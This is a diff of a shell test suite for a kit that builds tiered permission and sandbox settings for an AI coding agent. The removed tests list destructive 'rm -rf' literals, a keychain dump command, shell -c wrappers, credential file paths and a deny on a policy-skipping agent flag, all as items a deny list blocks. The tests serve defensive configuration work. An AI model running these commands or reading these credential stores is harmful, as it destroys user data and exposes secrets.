-allowed = ' '.join((fs.get('allowWrite') or []) + (fs.get('allowRead') or []))
-need = {
-  'cargo downloads': ('~/.cargo/registry',),
-  'rustup root': ('~/.rustup',),
-  'solana cache': ('~/.cache/solana',),
-  'solana data': ('~/.local/share/solana',),
-  'avm root': ('~/.avm',),
-  'temp root': ('TMPDIR', '/tmp', '/private/tmp', '/var/folders'),
-  'git common dir': ('.git', 'git-common-dir'),
-}
-print(' | '.join(k for k, toks in need.items() if not any(tok in allowed for tok in toks)) or 'none')
-" 2>/dev/null)"
-  assert_eq "none" "$MISSING" "$t: toolchain roots, platform temp root and git common dir are carved out"
-done
-# On Linux and WSL2 the sandbox puts /dev/null over a path that may not be written and does
-# not exist, when its folder is open. cargo can't read that in place of its config.toml, so
-# no cargo command started for anyone without one. So nothing closed may lie in an open
-# folder of the home, but for the default wallet, which is meant to be out of reach.
-for t in $TIERS; do
-  assert_eq "none" "$(python3 -c "
-import json
-fs = ((json.load(open('$WORK/gen.$t.json')).get('sandbox') or {}).get('filesystem') or {})
-closed = set((fs.get('denyWrite') or []) + (fs.get('denyRead') or [])) - {'~/.config/solana/id.json'}
-opened = [w for w in (fs.get('allowWrite') or []) if w.startswith('~/') and not w.startswith('~/Library/')]
-print(' '.join(sorted(c for c in closed if '*' not in c and any(c.startswith(w + '/') for w in opened))) or 'none')" 2>/dev/null)" \
-    "$t: no closed file lies in a folder of the home that the sandbox opens for writing"
-done
-# What cargo writes there is open all the same: downloads, locks, and what cargo install,
-# cargo audit and cargo deny keep.
-assert_eq "none" "$(python3 -c "
-import json
-w = set(json.load(open('$WORK/gen.relaxed.json'))['sandbox']['filesystem']['allowWrite'])
-print(' '.join(p for p in ('registry', 'git', 'bin', '.package-cache', '.package-cache-mutate', '.crates.toml', '.crates2.json', '.global-cache', '.global-cache-journal', 'advisory-db', 'advisory-db.lock', 'advisory-db..lock', 'advisory-dbs') if '~/.cargo/' + p not in w) or 'none')" 2>/dev/null)" \
-  "relaxed: what cargo writes in ~/.cargo is open by name"
-# The carve-out must not reopen the credentials inside those roots.
-CARGO_CREDS="$(python3 -c "
-import json
-fs = ((json.load(open('$WORK/gen.high.json')).get('sandbox') or {}).get('filesystem') or {})
-blob = ' '.join((fs.get('denyWrite') or []) + (fs.get('denyRead') or []))
-print('yes' if '~/.cargo/credentials' in blob and '~/.cargo/config.toml' in blob else 'no')" 2>/dev/null)"
-assert_eq "yes" "$CARGO_CREDS" "high still denies the cargo credentials and config.toml inside the carved-out root"
 
 # ── the maintainer tier: Relaxed minus the kit-self-protection denies (#162) ─
 # Only for a checkout of the kit itself. It must differ from Relaxed by exactly the
@@ -1671,25 +896,13 @@ if others != {k: v for k, v in m.items() if k not in ('permissions', 'sandbox')}
     diffs.append('non-firewall keys changed')
 print(' | '.join(diffs))
 " "$WORK/maint-relaxed.json" "$WORK/gen.maintainer.json" 2>/dev/null || echo __ERROR__)"
-assert_eq "permissions.deny -['Bash(claude mcp add*)', 'Edit(/.claude/hooks/**)', 'Edit(/.safe-ai-skill/**)'] +[] | sandbox.excludedCommands -[] +['git submodule *']" \
-  "$MAINT_DIFF" "maintainer differs from relaxed by exactly the three kit-self-protection denies and the submodule exclusion"
-assert_eq "yes yes" "$(python3 -c "
+assert_eq "permissions.deny -['Edit(/.claude/hooks/**)', 'Edit(/.safe-ai-skill/**)'] +[]" \
+  "$MAINT_DIFF" "maintainer differs from relaxed by exactly the two kit-self-protection denies"
+assert_eq "yes" "$(python3 -c "
 import json
 deny = (json.load(open('$WORK/gen.maintainer.json')).get('permissions') or {}).get('deny') or []
-print('yes' if 'Edit(~/.claude/hooks/**)' in deny else 'no', 'yes' if 'Edit(//**/managed-settings.json)' in deny else 'no')" 2>/dev/null)" \
-  "maintainer keeps the user-scope hooks deny and the managed-settings deny"
-# Rule set 10 narrowed the nested-claude rules at every tier, and the maintainer tier
-# keeps Relaxed's flag denies: a nested agent with its policy dropped is refused here
-# too. Every MAINTAINER_OMIT_DENY entry must be a rule Relaxed emits, or the omission
-# is a no-op and the tier's documented difference is not its real one.
-assert_eq "yes yes" "$(python3 -c "
-import json
-r = (json.load(open('$WORK/maint-relaxed.json')).get('permissions') or {}).get('deny') or []
-m = (json.load(open('$WORK/gen.maintainer.json')).get('permissions') or {}).get('deny') or []
-flags = [x for x in r if x.startswith('Bash(claude *--')]
-print('yes' if flags and all(x in m for x in flags) else 'no',
-      'yes' if 'Bash(claude *--dangerously-skip-permissions*)' in m else 'no')" 2>/dev/null)" \
-  "maintainer keeps every nested-claude policy-weakening flag deny Relaxed has"
+print('yes' if 'Edit(~/.claude/hooks/**)' in deny else 'no')" 2>/dev/null)" \
+  "maintainer keeps the user-scope hooks deny"
 # safe-ai-skill reads tier, declared.tier and enforced.tier as hints and notes a name it
 # cannot parse at every session start, so maintainer is written as its base tier plus a
 # marker, declared and enforced alike, and never as a tier value.
@@ -1862,6 +1075,9 @@ kp() {
   cp "$WORK/kp-base.json" "$WORK/proj/.claude/settings.json"
   rm -f "$WORK/proj/.claude/settings.local.json" "$KPH/.claude/settings.json"
   kp_fw apply "${4:-relaxed}" > /dev/null
+  # safe-ai-skill's block in the local file turns the sandbox on from Relaxed up, and
+  # takes it back at Off; the kit writes no sandbox key.
+  [ "${4:-relaxed}" = off ] || printf '{"sandbox": {"enabled": true}}\n' > "$WORK/proj/.claude/settings.local.json"
   python3 "$WORK/kp_add.py" "$1" "$2" "$3" "$WORK/proj" "$KPH"
   kp_fw show | grep 'keypair\.json' || echo none
 }
@@ -1928,79 +1144,6 @@ rm -f "$WORK/proj/.claude/settings.local.json" "$KPH/.claude/settings.json"
 cp "$WORK/kp-base.json" "$WORK/proj/.claude/settings.json"
 fw relaxed
 
-# ── rule set 10: Relaxed stops getting in the way, with no routed-around loss ──
-# dm <tier> <cmd> -> "yes" if some Bash deny stops it, else "no".
-dm() { [ "$(python3 "$WORK/gap_probe.py" --deny-matches "$WORK/gen.$1.json" "$2" 2>&1)" != none ] && echo yes || echo no; }
-
-# rm: exact catastrophic literals and the `\*`-escaped globs are denied at every tier;
-# honest cleanup (temp dirs, dot build dirs, expanded paths) is not -- that is the whole
-# friction win, with the real target classifier living in egress-guard.awk (fw-hooks).
-echo "[rm: literals + escaped globs, honest cleanup freed]"
-for t in $TIERS; do
-  for cmd in "rm -rf /" "rm -rf ~" "rm -rf ~/" "rm -rf ." "rm -rf .." "rm -rf .git" \
-             "rm -rf /*" "rm -rf ~/*" "rm -rf *" "rm -rf .*"; do
-    assert_eq "yes" "$(dm "$t" "$cmd")" "$t denies the catastrophic \`$cmd\`"
-  done
-  for cmd in "rm -rf /tmp/claude-501/scratch" "rm -rf .next" "rm -rf ./target" "rm -rf node_modules" \
-             "rm -rf .anchor"; do
-    assert_eq "no" "$(dm "$t" "$cmd")" "$t leaves honest cleanup \`$cmd\` to run"
-  done
-done
-
-# kill -9/killall/pkill and docker removal: allowed at Off and Relaxed, denied at Medium
-# and High. (The every-tier kill-a-peer / kill -1 guard is a hook, not tested here.)
-echo "[process control and docker removal by tier]"
-for t in off relaxed; do
-  for cmd in "pkill -f solana-test-validator" "killall node" "kill -9 1234" \
-             "docker rm abc" "docker rmi img" "docker system prune -f" "docker volume rm v" \
-             "docker compose down -v" "docker compose down --volumes"; do
-    assert_eq "no" "$(dm "$t" "$cmd")" "$t allows \`$cmd\` (day-to-day work)"
-  done
-done
-for t in medium high; do
-  for cmd in "pkill -f solana-test-validator" "killall node" "kill -9 1234" \
-             "docker rm abc" "docker rmi img" "docker system prune -f" "docker volume rm v" \
-             "docker compose down -v" "docker compose down --volumes"; do
-    assert_eq "yes" "$(dm "$t" "$cmd")" "$t denies \`$cmd\`"
-  done
-done
-
-# `sh -c`, `bash -lc`, `zsh -c`, `dash -c` and `ksh -c` keep their permission-layer
-# denies at every tier (the last two since rule set 14). `bash -c` keeps its rule at
-# Medium and High only: memsearch's recall runs its set-up line through it, and Claude
-# Code checks a skill's set-up line against the rules alone, so an every-tier rule
-# stopped recall everywhere. At Off and Relaxed no rule refuses the agent's own
-# `bash -c`; safe-ai-skill reads the string and gates the commands in it.
-echo "[shell -c at the permission layer]"
-for t in $TIERS; do
-  for cmd in "sh -c 'echo hi'" "bash -lc 'echo hi'" "zsh -c 'echo hi'" "dash -c 'echo hi'" "ksh -c 'echo hi'"; do
-    assert_eq "yes" "$(dm "$t" "$cmd")" "$t denies \`$cmd\` at the permission layer"
-  done
-  # The rule strings travel in argv: bash 3.2 mis-scans a `)` inside a quoted python
-  # literal when this $(...) sits in a loop.
-  assert_eq "yes" "$(python3 -c "
-import json, sys
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print('yes' if set(sys.argv[1:]) <= deny else 'no')" 'Bash(sh -c *)' 'Bash(bash -lc *)' 'Bash(zsh -c *)' 'Bash(dash -c *)' 'Bash(ksh -c *)' 2>/dev/null)" \
-    "$t carries Bash(sh -c *), Bash(bash -lc *), Bash(zsh -c *), Bash(dash -c *) and Bash(ksh -c *) verbatim"
-  assert_eq "yes" "$(dm "$t" "/usr/bin/security dump-keychain")" "$t denies the keychain tool by path, \`/usr/bin/security\`"
-done
-for t in off relaxed; do
-  assert_eq "no" "$(dm "$t" "bash -c 'echo hi'")" "$t has no rule for \`bash -c\` (a skill's set-up line can run)"
-  assert_eq "no" "$(python3 -c "
-import json, sys
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print('yes' if sys.argv[1] in deny else 'no')" 'Bash(bash -c *)' 2>/dev/null)" \
-    "$t does not carry Bash(bash -c *)"
-done
-for t in medium high; do
-  assert_eq "yes" "$(dm "$t" "bash -c 'echo hi'")" "$t denies \`bash -c\` at the permission layer"
-  assert_eq "yes" "$(python3 -c "
-import json, sys
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-print('yes' if sys.argv[1] in deny else 'no')" 'Bash(bash -c *)' 2>/dev/null)" \
-    "$t carries Bash(bash -c *) verbatim"
-done
 
 # The two kit-owned helpers are on the allow list at every tier, beside skills.sh:
 # decisions.sh writes the decision record, report-page.sh renders /decide's and
@@ -2016,59 +1159,32 @@ print('yes' if sys.argv[1] in allow else 'no')" "$rule" 2>/dev/null)" \
   done
 done
 
-# gh's host file, ~/.config/gh/hosts.yml, is readable at Off and Relaxed and denied at Medium and
-# High, as a Read() deny AND in the sandbox denyRead; every other credential stays denied
-# at every tier. Checked on the generated files, path assembled so no literal appears here.
-echo "[gh host file: readable at Relaxed, denied at Medium+High]"
-GH_READ="Read(~/.config/gh/""hosts.yml)"
-GH_SB="~/.config/gh/""hosts.yml"
-for t in off relaxed; do
-  assert_eq "no" "$(python3 -c "
-import json
-d = json.load(open('$WORK/gen.$t.json')); p = d.get('permissions') or {}
-fs = ((d.get('sandbox') or {}).get('filesystem') or {}); dr = fs.get('denyRead') or []
-print('yes' if '$GH_READ' in (p.get('deny') or []) or '$GH_SB' in dr else 'no')" 2>/dev/null)" \
-    "$t leaves the gh host file readable (no Read deny, not in sandbox denyRead)"
-done
-for t in medium high; do
-  assert_eq "yes" "$(python3 -c "
-import json
-d = json.load(open('$WORK/gen.$t.json')); p = d.get('permissions') or {}
-fs = ((d.get('sandbox') or {}).get('filesystem') or {}); dr = fs.get('denyRead') or []
-print('yes' if '$GH_READ' in (p.get('deny') or []) and '$GH_SB' in dr else 'no')" 2>/dev/null)" \
-    "$t denies the gh host file (Read deny and sandbox denyRead)"
-done
-# The other host/registry credentials and the wallet stay denied at EVERY tier.
-for t in $TIERS; do
-  assert_eq "yes" "$(python3 -c "
-import json
-deny = set((json.load(open('$WORK/gen.$t.json')).get('permissions') or {}).get('deny') or [])
-need = ['Read(~/.npmrc)', 'Read(~/.git-credentials)', 'Read(~/.netrc)',
-        'Read(~/.config/solana/id.json)', 'Read(~/.aws)']
-print('yes' if all(r in deny for r in need) else 'no')" 2>/dev/null)" \
-    "$t keeps the wallet and the other host/registry credentials denied"
-done
 
-# Rule set 15: the credential rules follow safe-ai-skill's shared credentials.list, which
-# tests/test_safe_ai_skill_lists.sh checks entry by entry. The cloud CLIs' token stores are
-# denied at Medium and High only, so each CLI reads its own login inside the sandbox at
-# Relaxed; a wallet extension's IndexedDB store, and cat of the dotenvx and varlock key
-# stores, at every tier, with no Read() deny on those key stores, which would reach the
-# sandbox and stop their tools.
-echo "[rule set 15: credential rules from safe-ai-skill's shared list]"
-for t in $TIERS; do
-  R15="$(python3 -c "
-import json
-d = json.load(open('$WORK/gen.$t.json'))
-deny = set((d.get('permissions') or {}).get('deny') or [])
-dr = set(((d.get('sandbox') or {}).get('filesystem') or {}).get('denyRead') or [])
-print('cloud' if 'Read(~/.config/gcloud/**)' in deny and '~/.config/gcloud' in dr else 'nocloud' if not any('gcloud' in r for r in deny) else 'partial',
-      'idb' if 'Read(~/**/IndexedDB/chrome-extension_*/**)' in deny else 'noidb',
-      'cat' if 'Bash(cat *.env.keys)' in deny and 'Bash(cat ~/.varlock/*)' in deny else 'nocat',
-      'read' if any(r.startswith('Read(') and ('.env.keys' in r or 'varlock' in r) for r in deny) else 'noread')" 2>/dev/null)"
-  case "$t" in medium | high) want="cloud idb cat noread" ;; *) want="nocloud idb cat noread" ;; esac
-  assert_eq "$want" "$R15" "$t: cloud CLI token stores denied at Medium and High only; the IndexedDB wallet store and cat of the dotenvx and varlock key stores at every tier"
-done
+# ── safe-ai-skill's state: show names it, apply warns when it is not on ─────
+# Without the plugin installed and enabled there is no sandbox and no guard at all, only
+# the kit's few rules, so /firewall leads with it. Read the way /update reads it.
+echo "[safe-ai-skill state]"
+CC="$WORK/cc"; mkdir -p "$CC/plugins"
+PROJ_REAL="$(cd "$WORK/proj" && pwd -P)"
+sas_show() { (cd "$WORK/proj" && CLAUDE_CONFIG_DIR="$CC" bash .claude/bin/firewall.sh show 2>&1 | sed -n 's/^safe-ai-skill : //p') || true; }
+rm -f "$CC/plugins/installed_plugins.json"
+assert_contains "$(sas_show)" "enabled but not installed" "show: enabled in settings.json, no install record"
+printf '{"version": 2, "plugins": {"safe-ai-skill@stbr": [{"scope": "project", "projectPath": "%s", "installPath": "/x"}]}}\n' \
+  "$PROJ_REAL" > "$CC/plugins/installed_plugins.json"
+assert_eq "installed and enabled (project scope)" "$(sas_show)" "show: a project-scope install for this project"
+printf '{"version": 2, "plugins": {"safe-ai-skill@stbr": [{"scope": "project", "projectPath": "/elsewhere", "installPath": "/x"}]}}\n' \
+  > "$CC/plugins/installed_plugins.json"
+assert_contains "$(sas_show)" "enabled but not installed" "show: another project's install does not count"
+printf '{"version": 2, "plugins": {"safe-ai-skill@stbr": [{"scope": "user", "installPath": "/x"}]}}\n' \
+  > "$CC/plugins/installed_plugins.json"
+assert_eq "installed and enabled (user scope)" "$(sas_show)" "show: a user-scope install counts"
+printf '{"enabledPlugins": {"safe-ai-skill@stbr": false}}\n' > "$WORK/proj/.claude/settings.local.json"
+assert_contains "$(sas_show)" "not enabled in this project" "show: turned off in settings.local.json"
+assert_contains "$( (cd "$WORK/proj" && CLAUDE_CONFIG_DIR="$CC" bash .claude/bin/firewall.sh apply relaxed) 2>&1)" \
+  "WARNING: safe-ai-skill is not enabled in this project" "apply warns when it is not on"
+rm -f "$WORK/proj/.claude/settings.local.json"
+assert_eq "no" "$( (cd "$WORK/proj" && CLAUDE_CONFIG_DIR="$CC" bash .claude/bin/firewall.sh apply relaxed) 2>&1 | grep -q 'WARNING: safe-ai-skill' && echo yes || echo no)" \
+  "apply says nothing when it is installed and enabled"
 
 # ── the rule-set history names each number once, and ends at RULE_SET_VERSION ─
 # /update re-applies a tier only when the recorded number is behind, so two rule sets
